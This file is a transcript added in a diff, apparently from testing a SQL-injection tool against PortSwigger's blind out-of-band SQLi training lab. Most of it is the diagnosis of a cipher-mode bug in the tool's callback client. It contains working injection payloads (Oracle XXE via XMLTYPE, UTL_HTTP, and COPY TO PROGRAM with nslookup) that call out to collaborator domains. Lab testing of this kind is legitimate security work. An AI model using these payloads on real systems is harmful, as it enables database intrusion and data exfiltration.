@@ -1,0 +1,185 @@
+# LAB-30 transcript — PortSwigger Academy "Blind SQL injection with out-of-band
+# interaction". Injection point: the TrackingId analytics cookie. The query runs
+# asynchronously, so there is no response signal and no timing signal; an
+# out-of-band callback is the only channel.
+#
+# LAB NOT SOLVED: the solve requires a callback to Burp Collaborator (Burp
+# Professional only). Every payload sent to three independent public
+# collaborators went unanswered by the target, while self-tests to the same
+# three registered within seconds.
+#
+# Code changed for this lab: internal/oast/interactsh.go (AES-CTR instead of
+# AES-CFB; loud undecodable-interaction reporting; Client.SelfTest),
+# internal/engine/engine.go (channel self-test at startup),
+# internal/detection/oob.go (readable silence, noise filtering),
+# internal/oast/crypto_test.go (new), internal/oast/interactsh_test.go (fake
+# server corrected to the real protocol).
+#
+# First-hand console output throughout.
+
+# ===========================================================================
+# PART 0 — the target
+# ===========================================================================
+
+$ curl -s -D- -o /dev/null https://<lab>/ | grep -iE '^(HTTP/2|set-cookie)'
+HTTP/2 200
+set-cookie: TrackingId=DkIN9rJ3MW4TcjNT; Secure; HttpOnly
+set-cookie: session=wbaEDzzKM4Q5Or540Kh3dyhijxwW0iUe; Secure; HttpOnly; SameSite=None
+
+$ curl -s https://<lab>/ | grep -oE "<title>[^<]*</title>|widgetcontainer-lab-status is-[a-z]+"
+<title>Blind SQL injection with out-of-band interaction</title>
+widgetcontainer-lab-status is-notsolved
+
+# Nothing the cookie contains changes the response.
+DkIN9rJ3MW4TcjNT                         code=200 size=11428 t=0.887217
+DkIN9rJ3MW4TcjNT'                        code=200 size=11428 t=0.587411
+DkIN9rJ3MW4TcjNT''                       code=200 size=11428 t=0.593972
+DkIN9rJ3MW4TcjNT' AND '1'='1             code=200 size=11428 t=0.607340
+
+# How the cookie is handled, which decides whether a payload survives:
+$ for v in 'abc%zz' 'abc%41' 'abc def' 'abc"x' 'abc;x' "abc'"; do
+    curl -sk -o /dev/null -w 'code=%{http_code}\n' https://<lab>/ -H "Cookie: TrackingId=$v"
+  done
+abc%zz       code=500      <- the value is URL-decoded server-side
+abc%41       code=200
+abc def      code=200
+abc"x        code=200
+abc;x        code=200      <- but ';' ends the cookie: the rest is another cookie
+abc'         code=200
+
+# ===========================================================================
+# PART 1 — the stock build: silence
+# ===========================================================================
+
+$ ./sqlex -u "https://<lab>/" --cookie "TrackingId=DkIN9rJ3MW4TcjNT" -t O -b \
+          --flush-session --threads 1
+
+[INFO] OOB domain: cowk8f4ysk0zlmconri9s143tm5elxtiv.oast.pro
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[WARNING] oob: no callback within 25s
+[WARNING] parameter 'TrackingId' does not appear to be injectable
+
+[CRITICAL] no injectable parameters found
+
+[STATS] 118 requests in 114.9s
+
+# ===========================================================================
+# PART 2 — is the channel or the target silent? (hand-driven)
+# ===========================================================================
+
+$ interactsh-client -json -o interactsh.log
+[INF] da818n3nop6m2n81h3mgyro5wgom8kzg4.oast.site
+
+# PortSwigger's own solution shape (Oracle XMLTYPE/XXE), URL-encoded so that the
+# ';' inside "%remote;" does not truncate the cookie:
+$ curl -sk -o /dev/null -w 'code=%{http_code}\n' https://<lab>/ \
+    -H "Cookie: TrackingId=$(urlencode "DkIN9rJ3MW4TcjNT' UNION SELECT EXTRACTVALUE(xmltype('<?xml version=\"1.0\"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM \"http://c3.<domain>/\"> %remote;]>'),'/l') FROM dual--")"
+code=200
+
+# Other shapes tried, all code=200, none of them called back:
+#   '||(SELECT EXTRACTVALUE(xmltype(...)) FROM dual)||'      (concat breakout)
+#   ' AND EXTRACTVALUE(xmltype(...)) IS NOT NULL--           (AND breakout)
+#   '||(SELECT UTL_INADDR.GET_HOST_ADDRESS('c4.<domain>') FROM dual)||'
+#   '||(SELECT UTL_HTTP.REQUEST('http://x.<domain>/') FROM dual)||'
+#   '; COPY (SELECT '') TO PROGRAM 'nslookup v8.<domain>';--
+#   ' AND (SELECT dblink_connect('host=v10.<domain> ...')) IS NOT NULL--
+#   ' AND (SELECT LOAD_FILE(CONCAT('\\\\v9.<domain>\\a')))--
+# and the same batch again against a second collaborator (oast.fun) and against
+# webhook.site (HTTP, unique path per payload).
+
+$ dig +short selftest.da818n3nop6m2n81h3mgyro5wgom8kzg4.oast.site @1.1.1.1
+178.128.16.97
+$ grep -o '"full-id":"[^"]*"' interactsh.log | sort -u
+"full-id":"da818n3nop6m2n81h3mgyro5wgom8kzg4"
+"full-id":"selftest.da818n3nop6m2n81h3mgyro5wgom8kzg4"
+
+# The self-test registers instantly; nothing from the lab ever appears. Same on
+# oast.fun. webhook.site logged only its own self-test:
+$ curl -s "https://webhook.site/token/<uuid>/requests?sorting=newest" | ...
+total: 1
+  GET https://webhook.site/<uuid>/selftest 2001:19f0:...
+
+# ===========================================================================
+# PART 3 — the real defect: callbacks were arriving and being discarded
+# ===========================================================================
+
+# Five-line harness against sqlex's own OAST client: register, resolve one
+# subdomain, poll.
+$ go run ./cmd/oastcheck            # temporary, removed after the diagnosis
+domain: 45hjdwx5atb6man8awufrgavm2oiqe652.oast.pro
+lookup probe1.45hjdwx5atb6man8awufrgavm2oiqe652.oast.pro [178.128.212.209] <nil>
+poll 0: 0 interactions err=<nil>
+poll 1: 0 interactions err=<nil>
+...
+
+# With debug instrumentation inside Poll:
+[oastdbg] poll id=k3g1xeej1at5emhekzl5 items=77 aeskey=344
+poll 0: 0 interactions err=<nil>
+[oastdbg] unmarshal error: invalid character '\b' in string literal plain[0:120]="{\"protocol\":\"dns\x9b\x1a\xd4Z/\xefDb\x1c\x8e\xf8k…"
+
+# 77 interactions received, none reported. The AES key decrypted fine (RSA-OAEP
+# would have errored), and the plaintext is correct for exactly one AES block
+# before turning to noise — the signature of a stream-mode mismatch.
+
+# Trying every stream mode against a real interaction:
+[oastdbg] mode=cfb-dec -> "{\"protocol\":\"dns\x9b\x1a\xd4Z/\xefDb\x1c\x8e\xf8k…"
+[oastdbg] mode=cfb-enc -> "{\"protocol\":\"dns\x84\xae\x13\x9a\xb3k\n\xf8\xbf…"
+[oastdbg] mode=ofb     -> "{\"protocol\":\"dns\x90\xa6\xdd\xd0\xf1\x92dB'c…"
+[oastdbg] mode=ctr     -> "{\"protocol\":\"dns\",\"unique-id\":\"a30pqb3kbp5qskukxhpivxzvybh8x"
+
+# interactsh sends IV || AES-CTR(plaintext). The client read it as CFB.
+# Fix: cipher.NewCFBDecrypter -> cipher.NewCTR in internal/oast/interactsh.go.
+
+$ go run ./cmd/oastcheck            # after the fix
+domain: vfm0qcgmh6obsa15pk45t5s823efsrwmz.oast.pro
+lookup probe1.vfm0qcgmh6obsa15pk45t5s823efsrwmz.oast.pro [178.128.212.209] <nil>
+poll 0: 89 interactions err=<nil>
+    dns vfm0qcgmh6obsa15pk45t5s823efsrwmz 2.189.44.98
+    dns vfm0qcgmh6obsa15pk45t5s823efsrwmz 2.189.44.14
+    ...
+
+# The old test suite had pinned the bug: TestRegisterAndPoll's fake interactsh
+# server encrypted with NewCFBEncrypter, i.e. the same wrong assumption as the
+# client, so the two agreed with each other and disagreed with interactsh.
+$ go test ./internal/oast/          # after fixing the client, before fixing the fake
+--- FAIL: TestRegisterAndPoll (0.03s)
+    interactsh_test.go:117: poll: poll: 1 interaction(s) received but none could be decoded
+
+# ===========================================================================
+# PART 4 — the fixed build against the lab
+# ===========================================================================
+
+$ ./sqlex -u "https://<lab>/" --cookie "TrackingId=DkIN9rJ3MW4TcjNT" -t O -b \
+          --flush-session --threads 1 --oast-timeout 40
+
+[INFO] OOB domain: ihjq1134en8860ykctidogf8zhajmv60g.oast.pro
+[INFO] OOB channel verified: a lookup from this host reached the collaborator
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[WARNING] oob: no payload-labelled callback within 40s (channel verified; 22 bare-domain lookup(s) ignored as resolver noise)
+[WARNING] parameter 'TrackingId' does not appear to be injectable
+
+[CRITICAL] no injectable parameters found
+
+[STATS] 118 requests in 100.6s
+
+# An intermediate build printed the uncorrelated callbacks before the bare-domain
+# filter was added, which is how they were identified as resolver noise:
+[WARNING] oob: 22 uncorrelated callback(s), none carrying a payload label: DNS ihjq1134en8860ykctidogf8zhajmv60g from 2.189.44.90; DNS ihjq1134en8860ykctidogf8zhajmv60g from 2.189.44.98; DNS ihjq1134en8860ykctidogf8zhajmv60g from 104.23.240.75
+
+# All of them are lookups of the bare domain from this host's own resolvers and
+# Cloudflare — the tail of the channel self-test, not the target. A later run
+# also saw '_.<domain>' service lookups, which is why the final build classifies
+# by "does this callback carry one of the labels we sent" rather than by shape:
+#
+# [WARNING] oob: no callback carried a payload label within 25s (channel verified;
+#           41 unrelated lookup(s) of the collaborator domain ignored as noise, -v 2 lists them)
+
+$ curl -s https://<lab>/ | grep -o 'widgetcontainer-lab-status is-[a-z]*'
+widgetcontainer-lab-status is-notsolved
+
+# Unsolved. The lab wants a Burp Collaborator callback; with a Collaborator
+# subdomain the command is:
+#   ./sqlex -u "https://<lab>/" --cookie "TrackingId=..." -t O -b --threads 1 \
+#           --oast-domain <subdomain>.oastify.com
+# sqlex then delivers the batch and correlation happens in Burp, because nothing
+# else can poll that server.
